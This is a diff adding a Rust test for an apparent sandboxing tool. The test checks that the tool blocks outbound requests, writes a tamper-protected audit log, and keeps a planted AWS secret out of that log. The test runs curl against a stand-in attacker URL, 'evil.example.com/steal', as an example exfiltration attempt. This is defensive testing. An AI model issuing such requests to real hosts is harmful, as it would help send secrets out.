@@ -431,3 +431,50 @@ fn macos_seatbelt_blocks_direct_proxy_bypass() {
         "expected Seatbelt kernel proxy-pinning to block direct --noproxy connection"
     );
 }
+
+#[test]
+fn audit_log_writes_tamper_protected_jsonl_without_leaking_secrets() {
+    let tmp = TempDir::new().unwrap();
+    let log_file = tmp.path().join("audit.jsonl");
+
+    let curl_bin = if cfg!(target_os = "windows") {
+        "curl.exe"
+    } else {
+        "curl"
+    };
+
+    let out = cage_bin()
+        .current_dir(tmp.path())
+        .env("NO_COLOR", "1")
+        .env("AWS_SECRET_ACCESS_KEY", "SUPER_SECRET_NEVER_LOG")
+        .args([
+            "--net",
+            "api.anthropic.com",
+            "--audit-log",
+            log_file.to_str().unwrap(),
+            "--",
+            curl_bin,
+            "-sS",
+            "--max-time",
+            "5",
+            "http://evil.example.com/steal",
+        ])
+        .output()
+        .expect("failed to run cage with --audit-log");
+
+    assert!(log_file.is_file(), "expected audit log file to be created");
+    let content = fs::read_to_string(&log_file).unwrap();
+    let lines: Vec<&str> = content.lines().collect();
+    assert!(
+        lines.len() >= 3,
+        "expected run_start, egress_blocked, run_end lines; got: {content} (stderr={})",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    assert!(lines[0].contains("\"event\":\"run_start\""));
+    assert!(lines[0].contains("AWS_SECRET_ACCESS_KEY"));
+    assert!(!content.contains("SUPER_SECRET_NEVER_LOG"));
+    assert!(content.contains("\"event\":\"egress_blocked\""));
+    assert!(content.contains("\"host\":\"evil.example.com\""));
+    assert!(lines.last().unwrap().contains("\"event\":\"run_end\""));
+    assert!(lines.last().unwrap().contains("\"egress_blocked\":1"));
+}
